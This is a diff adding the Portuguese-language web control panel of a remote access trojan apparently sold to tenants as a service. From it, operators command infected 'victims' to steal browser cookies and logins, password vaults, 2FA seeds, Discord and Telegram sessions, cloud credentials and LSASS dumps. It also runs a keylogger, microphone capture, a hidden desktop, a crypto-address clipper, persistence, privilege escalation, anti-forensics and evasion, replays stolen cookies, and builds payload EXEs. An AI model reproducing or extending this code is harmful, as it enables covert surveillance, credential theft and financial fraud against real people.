+  const safe = text.replace(/'/g, "''").replace(/"/g, '`"');
+  const script = psWrap(
+    "Add-Type -AssemblyName PresentationFramework;" +
+    "[System.Windows.MessageBox]::Show('" + safe + "','EU VEJO VOC\u00CA')"
+  );
+  toast('enviando...');
+  const out = await run('powershell', { script }, { quiet: true, timeout: 40000 });
+  toast(out && out.ok ? 'mensagem enviada' : 'falhou', out && out.ok ? 'ok' : 'err');
+};
+
+/* ------------------------------------------------ ferramentas do agente */
+const TOOLS = [
+  { type: 'evasion', label: 'evasion (status ETW/AMSI; anti-VM fica em hardening)' },
+  { type: 'dpapi_masterkeys', label: 'dpapi_masterkeys (masterkeys/Credentials/Vault e SID para offline)' },
+  { type: 'cert_store', label: 'cert_store (certificados do usuario e da maquina)' },
+  { type: 'migrate', label: 'migrate (injeta o stage em explorer/svchost e faz handoff)', perigo: 'Injeta o stage em explorer/svchost e encerra o agente atual. Continuar?' },
+  { type: 'hardening_config', label: 'hardening_config (liga/desliga anti-VM e anti-debug)', perigo: 'Altera configuracoes de evasao (anti-VM/anti-debug). Continuar?' },
+  { type: 'cloud_creds', label: 'cloud_creds (AWS/Azure/GCP IMDS + Kubernetes/ECS/EKS)' },
+  { type: 'vaults', label: 'vaults (KeePass/Bitwarden/1Password/LastPass/NordPass + FileZilla/WinSCP/PuTTY/RDP/AnyDesk/TeamViewer)' },
+  { type: 'elevate', label: 'elevate (enumera vetores e tenta token/Spooler)' },
+  { type: 'sysinfo', label: 'sysinfo' },
+  { type: 'msgbox', label: 'msgbox (mensagem na tela do alvo)', campos: [{ nome: 'titulo', rotulo: 'Titulo' }, { nome: 'texto', rotulo: 'Texto' }] },
+  { type: 'wallpaper', label: 'wallpaper (troca o papel de parede do alvo)', campos: [{ nome: 'path', rotulo: 'Caminho da imagem no alvo' }] },
+  { type: 'monitor_off', label: 'monitor_off (apaga a tela do alvo)' },
+  { type: 'hosts', label: 'hosts (adiciona/remove entrada no hosts do alvo)', campos: [{ nome: 'ip', rotulo: 'IP' }, { nome: 'host', rotulo: 'Host' }, { nome: 'remover', rotulo: '1 = remover' }] },
+  { type: 'power', label: 'power (desliga/reinicia/logoff do alvo)', campos: [{ nome: 'action', rotulo: 'shutdown | reboot | logoff | hibernate' }], perigo: true },
+  { type: 'play_sound', label: 'play_sound (toca um som no alvo)', campos: [{ nome: 'path', rotulo: 'WAV (vazio = som do sistema)' }] },
+  { type: 'clip_set', label: 'clip_set (escrever no clipboard do alvo)', campos: [{ nome: 'texto', rotulo: 'Texto' }] },
+  { type: 'open_url', label: 'open_url (abrir site no alvo)', campos: [{ nome: 'url', rotulo: 'URL' }] },
+  { type: 'abe_key', label: 'abe_key (master key do Chrome)' },
+  { type: 'abe_scan', label: 'abe_scan (candidatos na memoria)' },
+  { type: 'abe_cookies', label: 'abe_cookies (decifrar cookies)' },
+  { type: 'abe_v20', label: 'abe_v20 (chave + cookies e logins v20 por perfil, sem --kill)' },
+  { type: 'potato', label: 'potato (SeImpersonate -> SYSTEM via Spooler)' },
+  { type: 'clean', label: 'clean (anti-forense)', perigo: 'Executa limpeza antiforense e apaga rastros. Continuar?' },
+  { type: 'totp_scan', label: 'totp_scan (sementes 2FA)' },
+  { type: 'telegram_scan', label: 'telegram_scan (tdata)' },
+  { type: 'spoof_probe', label: 'spoof_probe (call stack)' },
+  { type: 'tdata_selftest', label: 'tdata_selftest (IGE)' },
+  { type: 'tdata_map', label: 'tdata_map (abrir tdata real)' },
+  { type: 'tdata_ecb_test', label: 'tdata_ecb_test (AES)' },
+  { type: 'clip_status', label: 'clip_status (estado do clipper)' },
+  { type: 'hvnc_status', label: 'hvnc_status (estado do HVNC)' },
+  { type: 'persist_status', label: 'persist_status (persistencia ativa)' },
+  { type: 'persist_repair', label: 'persist_repair (reparar persistencia)' },
+  { type: 'persist', label: 'persist (instalar persistencia)', campo: 'method', dica: 'metodo: all, registry, task, service', perigo: 'Instala persistencia no alvo. Continuar?' },
+  { type: 'lsass', label: 'lsass (dump do lsass)', campos: [{ k: 'path', d: 'caminho do dump (vazio = padrao do agente)', opcional: true }] },
+  { type: 'capabilities', label: 'capabilities (probe de defesas)', campos: [] },
+  { type: 'cred_candidates', label: 'cred_candidates (onde ha credencial)' },
+  { type: 'discord_token', label: 'discord_token (tokens do Discord)' },
+  { type: 'proc_priority', label: 'proc_priority (prioridade do processo)', campos: [{ k: 'pid', d: 'pid do processo' }, { k: 'priority', d: 'prioridade 0-31 (32 = padrao)' }] },
+  { type: 'keylog_start', label: 'keylog_start (keylogger em processo)' },
+  { type: 'keylog_stop', label: 'keylog_stop (parar keylogger)' },
+  { type: 'mic_stop', label: 'mic_stop (parar gravacao de audio)' },
+  { type: 'uninstall', label: 'uninstall (desinstalar do alvo)', perigo: 'Isso remove o agente do alvo. Continuar?' },
+  { type: 'microphone', label: 'microphone (gravar audio)' },
+  { type: 'shell_raw', label: 'shell_raw (comando, sem conversao)', campo: 'command', dica: 'comando' },
+  { type: 'uac', label: 'uac (executar elevado)', campo: 'command', dica: 'programa ou comando' },
+  { type: 'fs_hash', label: 'fs_hash (sha256 + tamanho de um arquivo)', campos: [{ nome: 'path', rotulo: 'Caminho absoluto no alvo' }] },
+  { type: 'shell_pty', label: 'shell_pty (terminal interativo ConPTY)', campo: 'command', dica: 'comando' },
+  { type: 'abe_cdp', label: 'abe_cdp (cookies v10/v20 pelo Chrome)' },
+  { type: 'browser_script', label: 'browser_script (Edge/Chrome headless via CDP)', campos: [
+    { nome: 'url', rotulo: 'URL (ex.: https://example.com)' },
+    { nome: 'script', rotulo: 'JavaScript (ex.: document.title)' },
+    { nome: 'timeout_ms', rotulo: 'Timeout em ms (opcional)', opcional: true },
+  ] },
+  { type: 'module_load', label: 'module_load (DLL assinada em memoria)', campo: 'name', dica: 'nome do modulo (ex.: demo)' },
+  { type: 'bof', label: 'bof (executar BOF/COFF x64 em memoria)', campos: [
+    { nome: 'bof_b64', rotulo: 'Arquivo BOF/COFF (.o)', tipo: 'file' },
+    { nome: 'args_hex', rotulo: 'Argumentos Beacon (hex; vazio = sem args)', opcional: true },
+  ] },
+];
+// Menu de ferramentas com busca e formulario inline. Antes era um prompt
+// numerado com 35 itens, sem filtro e mostrando "undefined" nos campos.
+function openTools() {
+  const c = client();
+  if (!c) return;
+  const overlay = document.createElement('div');
+  overlay.style.cssText = 'position:fixed;inset:0;background:rgba(0,0,0,.6);z-index:99999;display:flex;align-items:center;justify-content:center;padding:16px';
+  const caixa = document.createElement('div');
+  caixa.style.cssText = 'background:#0f172a;border:1px solid #334155;border-radius:12px;width:min(600px,94vw);max-height:82vh;display:flex;flex-direction:column;color:#e2e8f0;font:14px system-ui;box-shadow:0 24px 60px rgba(0,0,0,.5)';
+  const topo = document.createElement('div');
+  topo.style.cssText = 'display:flex;align-items:center;gap:10px;padding:14px 16px;border-bottom:1px solid #334155';
+  const titulo = document.createElement('strong');
+  titulo.textContent = 'Ferramentas do agente';
+  titulo.style.cssText = 'font-size:15px;flex:1';
+  const fechar = document.createElement('button');
+  fechar.textContent = 'x';
+  fechar.style.cssText = 'background:transparent;border:0;color:#94a3b8;font-size:20px;cursor:pointer;line-height:1';
+  fechar.onclick = () => overlay.remove();
+  topo.append(titulo, fechar);
+  const busca = document.createElement('input');
+  busca.placeholder = 'filtrar ferramenta...';
+  busca.style.cssText = 'margin:12px 16px 6px;padding:9px 12px;background:#070d18;border:1px solid #334155;border-radius:8px;color:#e2e8f0;outline:none';
+  const lista = document.createElement('div');
+  lista.style.cssText = 'overflow:auto;padding:6px 8px 14px';
+  caixa.append(topo, busca, lista);
+  overlay.appendChild(caixa);
+  overlay.onclick = (ev) => { if (ev.target === overlay) overlay.remove(); };
+
+  const executar = async (t, payload) => {
+    toast('executando ' + t.label + '...');
+    const out = await run(t.type, payload || {}, { quiet: true, timeout: 60000 });
+    const texto = out ? JSON.stringify(out, null, 2) : 'sem resposta';
+    const win = window.open('', '_blank');
+    if (win) {
+      win.document.write('<title>' + t.type + '</title><pre style="font:13px Consolas,monospace;padding:16px;white-space:pre-wrap">' +
+        texto.replace(/[<>&]/g, (m) => ({ '<': '&lt;', '>': '&gt;', '&': '&amp;' }[m])) + '</pre>');
+      win.document.close();
+    }
+    toast(t.type + ': ok', 'ok');
+  };
+
+  const formulario = (t) => {
+    lista.innerHTML = '';
+    const campos = t.campos || (t.campo ? [{ nome: t.campo, rotulo: t.dica || t.campo }] : []);
+    const valores = {};
+    for (const item of campos) {
+      const rotulo = item.d || item.rotulo || item.nome || 'valor';
+      const chave = item.k || item.nome;
+      const lab = document.createElement('label');
+      lab.textContent = rotulo;
+      lab.style.cssText = 'display:block;margin:10px 10px 4px;color:#94a3b8;font-size:12px';
+      const inp = document.createElement('input');
+      inp.style.cssText = 'display:block;width:calc(100% - 20px);margin:0 10px;padding:8px 10px;background:#070d18;border:1px solid #334155;border-radius:6px;color:#e2e8f0;outline:none';
+      if (item.tipo === 'file') {
+        inp.type = 'file';
+        inp.accept = '.o,.obj,.bin';
+        inp.onchange = async () => {
+          const file = inp.files && inp.files[0];
+          if (!file) { valores[chave] = ''; return; }
+          const bytes = new Uint8Array(await file.arrayBuffer());
+          let binary = '';
+          for (let i = 0; i < bytes.length; i += 0x8000) {
+            binary += String.fromCharCode.apply(null, bytes.subarray(i, i + 0x8000));
+          }
+          valores[chave] = btoa(binary);
+        };
+      } else {
+        inp.oninput = () => { valores[chave] = inp.value; };
+      }
+      valores[chave] = '';
+      lista.append(lab, inp);
+    }
+    const acoes = document.createElement('div');
+    acoes.style.cssText = 'display:flex;gap:8px;margin:14px 10px 4px';
+    const voltar = document.createElement('button');
+    voltar.textContent = 'voltar';
+    voltar.style.cssText = 'padding:8px 14px;background:transparent;border:1px solid #334155;border-radius:8px;color:#e2e8f0;cursor:pointer';
+    voltar.onclick = pintar;
+    const ok = document.createElement('button');
+    ok.textContent = t.perigo ? 'executar (cuidado)' : 'executar';
+    ok.style.cssText = 'padding:8px 14px;background:#dc2626;border:0;border-radius:8px;color:#fff;cursor:pointer;font-weight:600';
+    ok.onclick = async () => {
+      if (t.perigo && !confirm(t.perigo)) return;
+      for (const item of campos) {
+        const chave = item.k || item.nome;
+        if (!String(valores[chave] || '').trim() && !item.opcional) { toast('valor vazio em ' + chave, 'err'); return; }
+      }
+      overlay.remove();
+      await executar(t, valores);
+    };
+    acoes.append(voltar, ok);
+    lista.appendChild(acoes);
+  };
+
+  const pintar = () => {
+    const termo = busca.value.trim().toLowerCase();
+    lista.innerHTML = '';
+    TOOLS.forEach((t) => {
+      if (termo && !t.label.toLowerCase().includes(termo) && !t.type.includes(termo)) return;
+      const b = document.createElement('button');
+      b.textContent = t.label;
+      b.style.cssText = 'display:block;width:100%;text-align:left;padding:8px 10px;margin:2px 0;background:transparent;border:0;border-radius:7px;color:#e2e8f0;cursor:pointer;font:13px system-ui';
+      b.onmouseenter = () => { b.style.background = '#1e293b'; };
+      b.onmouseleave = () => { b.style.background = 'transparent'; };
+      b.onclick = () => { if (t.campos || t.campo) formulario(t); else { overlay.remove(); executar(t, {}); } };
+      lista.appendChild(b);
+    });
+    if (!lista.children.length) {
+      const vazio = document.createElement('div');
+      vazio.textContent = 'nenhuma ferramenta para "' + termo + '"';
+      vazio.style.cssText = 'padding:12px 10px;color:#64748b';
+      lista.appendChild(vazio);
+    }
+  };
+  busca.oninput = pintar;
+  pintar();
+  busca.focus();
+  document.body.appendChild(overlay);
+}
+
+/* ------------------------------------------------ pivot SOCKS5 */
+async function openPivot() {
+  const c = client();
+  if (!c) return;
+  try {
+    const res = await fetch('/api/client/proxy', {
+      method: 'POST', headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ client: c.id }),
+    });
+    const data = await res.json();
+    if (!data || !data.ok) { toast((data && data.error) || 'pivot falhou', 'err'); return; }
+    const cmd = 'ssh -N -L 1080:127.0.0.1:' + data.port + ' root@SEU_SERVIDOR';
+    prompt('SOCKS5 reverso pronto no servidor:\n\n' + data.socks +
+      '\n\nPara usar do seu PC, tunelize a porta:\n' + cmd +
+      '\n\nDepois configure navegador/cliente para 127.0.0.1:1080.', cmd);
+  } catch (error) {
+    toast('pivot falhou: ' + error.message, 'err');
+  }
+}
+
+/* ------------------------------------------------ replay de sessao */
+// Abre o site no Chrome do operador saindo pelo proxy do alvo, com os cookies
+// roubados injetados. Devolve o print da sessao ja autenticada.
+async function openReplay() {
+  const c = client();
+  if (!c) return;
+  const url = prompt('URL para abrir na sessao do alvo (ex.: https://site.com)');
+  if (!url) return;
+  let cookies = [];
+  if (Array.isArray(c.cookies)) cookies = c.cookies;
+  else if (typeof c.cookies === 'string' && c.cookies.trim()) {
+    try { cookies = JSON.parse(c.cookies); } catch { cookies = []; }
+  }
+  toast('abrindo no navegador do alvo...');
+  const token = new URLSearchParams(location.search).get('token') || '';
+  let out = { ok: false };
+  try {
+    const res = await fetch('/api/replay?token=' + encodeURIComponent(token), {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ client: c.id, url, cookies }),
+    });
+    out = await res.json();
+  } catch (error) {
+    out = { ok: false, error: String(error.message || error) };
+  }
+  if (!out || !out.ok) { toast(out && out.error ? out.error : 'replay falhou', 'err'); return; }
+  const win = window.open('', '_blank');
+  if (win) {
+    win.document.write('<title>replay</title><img style="max-width:100%" src="data:image/jpeg;base64,' + out.image + '">');
+    win.document.close();
+  }
+  toast('replay ok â€” ' + out.cookies + ' cookies, proxy ' + out.proxy, 'ok');
+}
+
+/* ------------------------------------------------ clipper */
+let clipOn = false;
+async function openClipper() {
+  const c = client();
+  if (!c) return;
+  if (clipOn) {
+    await run('clip_stop', {}, { quiet: true, timeout: 20000 });
+    clipOn = false;
+    toast('clipper desligado', 'ok');
+    return;
+  }
+  const input = prompt('Enderecos (moeda:endereco, separados por virgula)\n\nEx.: btc:1Boat...,eth:0xAbc...,trx:T...,xmr:4...');
+  if (!input || !input.trim()) return;
+  const out = await run('clip_start', { addresses: input.trim() }, { quiet: true, timeout: 25000 });
+  if (!out || !out.ok) { toast('clipper nao ligou', 'err'); return; }
+  clipOn = true;
+  toast('clipper ligado â€” enderecos validos sao trocados no clipboard', 'ok');
+}
+
+/* ------------------------------------------------ hvnc */
+// Desktop oculto: o dono nao ve nada do que acontece. Usa o MESMO viewer do
+// Remote Desktop â€” o agente troca a fonte do video quando o HVNC esta ativo.
+let hvncOn = false;
+async function openHvnc() {
+  const c = client();
+  if (!c) return;
+  if (hvncOn) {
+    await run('hvnc_stop', {}, { quiet: true, timeout: 20000 });
+    hvncOn = false;
+    toast('desktop oculto fechado', 'ok');
+    return;
+  }
+  toast('abrindo desktop oculto...');
+  const out = await run('hvnc_start', { app: 'explorer.exe' }, { quiet: true, timeout: 40000 });
+  if (!out || !out.ok) {
+    toast('nao abriu o desktop oculto', 'err');
+    return;
+  }
+  hvncOn = true;
+  toast('HVNC ativo â€” o alvo nao ve esta tela', 'ok');
+  openDesktop();
+}
+
+/* ------------------------------------------------ login discord */
+// Abre a conta do alvo numa aba: a pagina discord.html pede o token ao agente,
+// valida no Discord e monta a conta (servidores, canais, mensagens, envio).
+function openDiscordLogin() {
+  const c = client();
+  if (!c) return;
+  const token = localStorage.getItem('twoplayers_token') || '';
+  const url = 'discord.html?client=' + encodeURIComponent(c.id) +
+              (token ? '&token=' + encodeURIComponent(token) : '');
+  const win = window.open(url, '_blank');
+  if (!win) toast('o navegador bloqueou a aba â€” libere pop-up para este site', 'err');
+}
+
+/* ------------------------------------------------ info */
+async function openInfo() {
+  const c = client();
+  if (!c) return;
+  $('infoWho').textContent = c.name || c.id;
+  $('infoBody').textContent = 'carregando...';
+  $('infoSheet').classList.add('on');
+  const [hardening, persist, monitors] = await Promise.all([
+    run('hardening', {}, { quiet: true, timeout: 15000 }),
+    run('persist_status', {}, { quiet: true, timeout: 25000 }),
+    run('monitors', {}, { quiet: true, timeout: 15000 }),
+  ]);
+  $('infoBody').textContent = JSON.stringify({
+    maquina: c, hardening, persistencia: persist, monitores: monitors,
+  }, null, 2);
+}
+$('infoClose').onclick = () => $('infoSheet').classList.remove('on');
+
+/* ------------------------------------------------ aberturas / eventos */
+async function refreshOpens() {
+  try {
+    const data = await api('/api/opens?limit=800');
+    state.opens = data.opens || [];
+    $('opensCount').textContent = state.opens.length + ' registro(s)';
+    const wrap = $('opensWrap');
+    if (!state.opens.length) { wrap.innerHTML = '<div class="empty">nada ainda</div>'; return; }
+    wrap.innerHTML = `<table><thead><tr><th>maquina</th><th>usuario</th><th>ip publico</th><th>pais</th>
+      <th>sistema</th><th>instalado em</th><th>registrado em</th></tr></thead><tbody>${state.opens.map((o) => `
+      <tr class="${o.online ? '' : 'dim'}">
+        <td><span class="dot ${o.online ? 'on' : ''}"></span><b>${esc(o.name || o.agent_id)}</b></td>
+        <td>${esc(o.user || 'â€”')}</td>
+        <td class="mono dim">${esc(o.public_ip || 'â€”')}</td>
+        <td>${o.flag ? o.flag + ' ' : ''}${esc(o.country || 'â€”')}</td>
+        <td class="dim">${esc((o.os || 'â€”').replace('Windows ', 'Win '))}</td>
+        <td class="mono">${esc(o.install_date || 'â€”')}</td>
+        <td class="dim">${esc(new Date(o.seen_at_ms).toLocaleString('pt-BR'))}</td>
+      </tr>`).join('')}</tbody></table>`;
+  } catch (error) { toast('aberturas: ' + error.message, 'err'); }
+}
+
+async function refreshEvents() {
+  try {
+    const data = await api('/api/timeline?limit=300');
+    const wrap = $('eventsWrap');
+    const todos = data.entries || [];
+    if (!todos.length) { wrap.innerHTML = '<div class="empty">sem registros</div>'; return; }
+    // Com um alvo selecionado, a linha do tempo mostra so o que e dele.
+    const filtrados = state.selected
+      ? todos.filter((e) => !e.agent_id || e.agent_id === state.selected)
+      : todos;
+    if (!filtrados.length) { wrap.innerHTML = '<div class="empty">sem registros deste alvo</div>'; return; }
+    const titulo = state.selected ? ' (so deste alvo)' : '';
+    wrap.innerHTML = `<table><thead><tr><th>quando${esc(titulo)}</th><th>origem</th><th>tipo</th><th>tecnica</th><th>alvo</th><th>detalhe</th></tr></thead><tbody>${filtrados.map((e) => `
+      <tr><td class="mono dim">${esc(new Date(e.at_ms).toLocaleString('pt-BR'))}</td>
+      <td><span class="pill">${e.source === 'command' ? 'comando' : 'evento'}</span></td>
+      <td><span class="pill">${esc(e.kind || '')}</span></td>
+      <td>${e.technique ? `<span class="pill" title="${esc(e.technique.name_pt || e.technique.name || '')}">${esc(e.technique.id)}</span>` : '<span class="dim">-</span>'}</td>
+      <td class="mono dim">${esc(e.agent_name || e.agent_id || '')}</td>
+      <td>${esc(e.detail || '')}</td></tr>`).join('')}</tbody></table>`;
+  } catch (error) { toast('linha do tempo: ' + error.message, 'err'); }
+}
+
+async function refreshMitre() {
+  try {
+    const data = await api('/api/mitre');
+    const wrap = $('mitreWrap');
+    const rows = (data.techniques || []).map((t) => `<tr>
+      <td>${esc(t.tactic || '')}</td>
+      <td class="mono">${esc(t.id)}</td>
+      <td>${esc(t.name_pt || t.name)}<div class="dim" style="font-size:11px">${esc(t.name || '')}</div></td>
+      <td><b>${t.count}</b></td>
+      <td>${t.command_count}</td>
+      <td>${t.event_count}</td>
+      <td class="dim">${esc((t.agents || []).map((a) => a.name).join(', '))}</td>
+      <td class="mono dim">${esc(t.last_at || '')}</td>
+    </tr>`).join('');
+    const unmapped = (data.unmapped || []).length
+      ? `<div class="dim" style="padding:10px 12px">Sem tecnica: ${esc((data.unmapped || []).map((u) => u.type + ' (' + u.count + ')').join(', '))}</div>`
+      : '';
+    wrap.innerHTML = `<div class="dim" style="padding:10px 12px;line-height:1.7">
+      Escopo: ${esc(data.scope || '')} &middot; ${data.techniques.length} tecnica(s) &middot; ${data.total_commands} comando(s) &middot; ${data.total_events} evento(s)
+      <div style="font-size:11px">${esc(data.disclaimer || '')}</div>
+    </div>
+    <table><thead><tr><th>Tatica</th><th>ID</th><th>Tecnica</th><th>Total</th><th>Comandos</th><th>Eventos</th><th>Alvos</th><th>Ultimo</th></tr></thead>
+    <tbody>${rows || '<tr><td colspan="8" class="dim">nenhuma tecnica observada</td></tr>'}</tbody></table>${unmapped}`;
+  } catch (error) { toast('MITRE: ' + error.message, 'err'); }
+}
+
+/* ------------------------------------------------ topo */
+$('btnExport').onclick = () => { location.href = q('/api/export'); };
+$('btnBackup').onclick = () => { location.href = q('/api/backup'); };
+$('btnRestore').onclick = () => askConfirm('Restaurar vÃ­timas apagadas do backup?', async () => {
+  try {
+    const r = await api('/api/victims/restore', 'POST', {});
+    if (r && r.ok) {
+      toast('vÃ­timas restauradas: ' + (r.agents_restored || 0), 'ok');
+      refreshClients();
+    } else {
+      toast((r && r.error) || 'falhou', 'err');
+    }
+  } catch (e) {
+    toast('restaurar: ' + e.message, 'err');
+  }
+});
+if ($('navBackup')) $('navBackup').onclick = () => { location.href = q('/api/backup'); };
+if ($('navRestore')) $('navRestore').onclick = () => $('btnRestore').click();
+if ($('navSessions')) $('navSessions').onclick = async () => {
+  try {
+    const data = await api('/api/sessions');
+    const rows = data.sessions || [];
+    if (!rows.length) { toast('nenhuma sessÃ£o ativa', 'ok'); return; }
+    const text = rows.map((s) => (s.current ? '* ' : '  ') + new Date(s.seen_at).toLocaleString('pt-BR') + ' | ' + (s.ip || '-') + ' | ' + (s.hwid ? s.hwid.slice(0, 12) + '...' : 'sem HWID')).join('\n');
+    if (!confirm('SessÃµes ativas (' + rows.length + '):\n\n' + text + '\n\nRevogar todas as OUTRAS sessÃµes deste login?')) return;
+    const out = await api('/api/sessions/revoke', 'POST', { others: true });
+    toast(out.ok ? ('sessÃµes revogadas: ' + (out.revoked || 0)) : (out.error || 'falhou'), out.ok ? 'ok' : 'err');
+  } catch (e) { toast('sessÃµes: ' + e.message, 'err'); }
+};
+/* ------------------------------------------------ credenciais */
+async function openCredentials() {
+  if (!state.selected) { toast('selecione uma maquina', 'err'); return; }
+  const alvo = client();
+  const overlay = document.createElement('div');
+  overlay.style.cssText = 'position:fixed;inset:0;background:rgba(0,0,0,.72);z-index:100000;display:flex;align-items:center;justify-content:center;padding:16px';
+  const box = document.createElement('div');
+  box.style.cssText = 'position:relative;background:#0f172a;border:1px solid #334155;border-radius:14px;width:min(940px,95vw);height:min(84vh,820px);display:flex;flex-direction:column;padding:18px;color:#e2e8f0;font:13px system-ui;box-shadow:0 24px 70px rgba(0,0,0,.6)';
+  const title = document.createElement('h3');
+  title.textContent = 'CREDENCIAIS - ' + (alvo ? (alvo.name || alvo.id) : '');
+  title.style.cssText = 'margin:0 0 6px;font-size:16px;flex:none';
+  const note = document.createElement('p');
+  note.textContent = 'Coleta no alvo selecionado. Resultado bruto exibido abaixo. Use somente em ambiente autorizado.';
+  note.style.cssText = 'margin:0 0 10px;color:#94a3b8;line-height:1.4;flex:none';
+  const status = document.createElement('div');
+  status.style.cssText = 'min-height:18px;color:#93c5fd;font-size:12px;margin-bottom:8px;flex:none';
+  const actions = document.createElement('div');
+  actions.style.cssText = 'display:flex;flex-wrap:wrap;gap:8px;margin-bottom:10px;flex:none';
+  const result = document.createElement('pre');
+  result.style.cssText = 'flex:1;min-height:120px;margin:0;padding:12px;background:#070d18;border:1px solid #334155;border-radius:8px;color:#cbd5e1;overflow:auto;white-space:pre-wrap;word-break:break-word;font:12px Consolas,monospace';
+  result.textContent = 'Escolha uma coleta acima.';
+  const close = document.createElement('button');
+  close.textContent = 'x';
+  close.style.cssText = 'position:absolute;right:18px;top:10px;border:0;background:transparent;color:#94a3b8;font-size:20px;cursor:pointer;line-height:1';
+  let busy = false;
+  const setBusy = (value) => {
+    busy = value;
+    for (const btn of actions.querySelectorAll('button')) btn.disabled = value;
+  };
+  const buttons = [
+    ['ABE v20 (cookies/logins)', 'abe_v20', 180000],
+    ['Cofres + KeePass/SSH/RDP', 'vaults', 120000],
+    ['Certificados (user/machine + PFX)', 'cert_store', 120000],
+    ['Cloud (AWS/Azure/GCP/K8s)', 'cloud_creds', 120000],
+    ['2FA/TOTP', 'totp_scan', 60000],
+    ['DPAPI masterkeys', 'dpapi_masterkeys', 120000],
+  ];
+  for (const [label, type, timeout] of buttons) {
+    const btn = document.createElement('button');
+    btn.textContent = label;
+    btn.className = 'iconbtn';
+    btn.onclick = async () => {
+      if (busy) return;
+      setBusy(true);
+      status.textContent = 'executando ' + type + ' no alvo...';
+      result.textContent = '';
+      try {
+        const out = await run(type, {}, { quiet: true, timeout });
+        if (!out) throw new Error('sem resposta do alvo');
+        const text = JSON.stringify(out, null, 2);
+        result.textContent = text.length > 300000 ? text.slice(0, 300000) + '\n... (truncado)' : text;
+        status.textContent = type + ': concluido';
+      } catch (error) {
+        result.textContent = '';
+        status.textContent = 'erro: ' + (error && error.message ? error.message : String(error));
+      } finally {
+        setBusy(false);
+      }
+    };
+    actions.appendChild(btn);
+  }
+  close.onclick = () => overlay.remove();
+  overlay.onclick = (fechar) => { if (fechar.target === overlay) overlay.remove(); };
+  box.append(title, note, status, actions, result, close);
+  overlay.appendChild(box);
+  document.body.appendChild(overlay);
+}
+
+(async () => {
+  try {
+    const me = await (await fetch('/api/me', { credentials: 'same-origin' })).json();
+    const role = String(me.role || '');
+    const badge = $('roleBadge');
+    if (badge) {
+      const dono = role === 'root';
+      badge.textContent = dono ? 'DONO' : role === 'viewer' ? 'LEITOR' : 'CLIENTE';
+      badge.className = 'role-chip on ' + (dono ? 'dono' : 'cliente');
+      badge.title = (dono ? 'Dono: enxerga todos os alvos e gerencia logins' : 'Cliente: enxerga somente os alvos do proprio login')
+        + (me.username ? ' Â· ' + me.username : '');
+    }
+    if (role === 'root') {
+      const nav = $('navOwner');
+      const group = $('ownerGroup');
+      const frame = $('ownerFrame');
+      if (nav) nav.style.display = 'flex';
+      if (group) group.style.display = 'block';
+      if (frame && !frame.getAttribute('src')) frame.setAttribute('src', '/admin?embed=1');
+      const cloneRoot = $('navClone');
+      if (cloneRoot) { cloneRoot.style.display = 'flex'; cloneRoot.onclick = openClone; }
+      const replayRoot = $('navReplay');
+      if (replayRoot) { replayRoot.style.display = 'flex'; replayRoot.onclick = openReplay; }
+      const dpapiRoot = $('navDpapi');
+      if (dpapiRoot) { dpapiRoot.style.display = 'flex'; dpapiRoot.onclick = openDpapiOffline; }
+      const credsRoot = $('navCreds');
+      if (credsRoot) { credsRoot.style.display = 'flex'; credsRoot.onclick = openCredentials; }
+      return;
+    }
+    if (role !== 'tenant') return;
+    const btn = $('navBuild');
+    if (!btn) return;
+    btn.style.display = 'flex';
+    const cloneTenant = $('navClone');
+    if (cloneTenant) { cloneTenant.style.display = 'flex'; cloneTenant.onclick = openClone; }
+    const replayTenant = $('navReplay');
+    if (replayTenant) { replayTenant.style.display = 'flex'; replayTenant.onclick = openReplay; }
+    const dpapiTenant = $('navDpapi');
+    if (dpapiTenant) { dpapiTenant.style.display = 'flex'; dpapiTenant.onclick = openDpapiOffline; }
+    const credsTenant = $('navCreds');
+    if (credsTenant) { credsTenant.style.display = 'flex'; credsTenant.onclick = openCredentials; }
+    btn.onclick = async () => {
+      btn.disabled = true;
+      toast('gerando o EXE deste login...');
+      try {
+        const r = await fetch('/api/build', {
+          method: 'POST',
+          credentials: 'same-origin',
+          headers: { 'Content-Type': 'application/json' },
+          body: '{}',
+        });
+        if (!r.ok) {
+          let msg = 'falhou';
+          try { msg = (await r.json()).error || msg; } catch { /* resposta nao JSON */ }
+          toast(msg, 'err');
+          return;
+        }
+        const blob = await r.blob();
+        const a = document.createElement('a');
+        a.href = URL.createObjectURL(blob);
+        a.download = '2players-' + String(me.username || 'cliente').replace(/[^A-Za-z0-9_-]+/g, '_') + '.exe';
+        a.click();
+        URL.revokeObjectURL(a.href);
+        toast('EXE gerado (' + Math.round(blob.size / 1024) + ' KB)', 'ok');
+      } catch (e) {
+        toast('gerar exe: ' + e.message, 'err');
+      } finally {
+        btn.disabled = false;
+      }
+    };
+  } catch { /* sem /api/me: botao fica oculto */ }
+})();
+
+async function refreshStatus() {
+  try {
+    const status = await api('/api/status');
+    const box = $('syncBox');
+    if (status.sync === 'ok') { box.className = 'sync on'; $('syncText').textContent = 'nuvem ok'; }
+    else if (status.sync === 'off') { box.className = 'sync off'; $('syncText').textContent = 'nuvem off'; }
+    else { box.className = 'sync'; $('syncText').textContent = 'nuvem local'; }
+  } catch { /* silencioso */ }
+}
+
+/* ------------------------------------------------ boot */
+// ?tv=1 abre o Modo TV direto (link para deixar num monitor). A flag pediuTv
+// foi capturada antes do replaceState, que apaga a query da URL.
+if (pediuTv) {
+  try { tvAbrir(); } catch (erro) { /* boot cedo: o reforco abaixo resolve */ }
+  setTimeout(() => { if ($('tvModo') && $('tvModo').style.display === 'none') tvAbrir(); }, 1500);
+}
+refreshStatus();
+refreshAlertas();
+pedirNotificacao();
+refreshClients();
+refreshOpens();
+if (window.EventSource) {
+  const stream = new EventSource('/api/stream');
+  stream.addEventListener('tick', () => { refreshClients(); });
+} else {
+  setInterval(refreshClients, 2500);
+}
+setInterval(refreshClients, 15000);
+setInterval(refreshStatus, 15000);
+setInterval(() => {
+  if (state.tab === 'opens') refreshOpens();
+  if (state.tab === 'events') refreshEvents();
+  if (state.tab === 'mitre') refreshMitre();
+}, 6000);
+})();
+</script>
+<script>
+addEventListener('mousemove', (event) => {
+  document.body.style.setProperty('--mx', event.clientX + 'px');
+  document.body.style.setProperty('--my', event.clientY + 'px');
+}, { passive: true });
+</script>
+</body>
+</html>
+
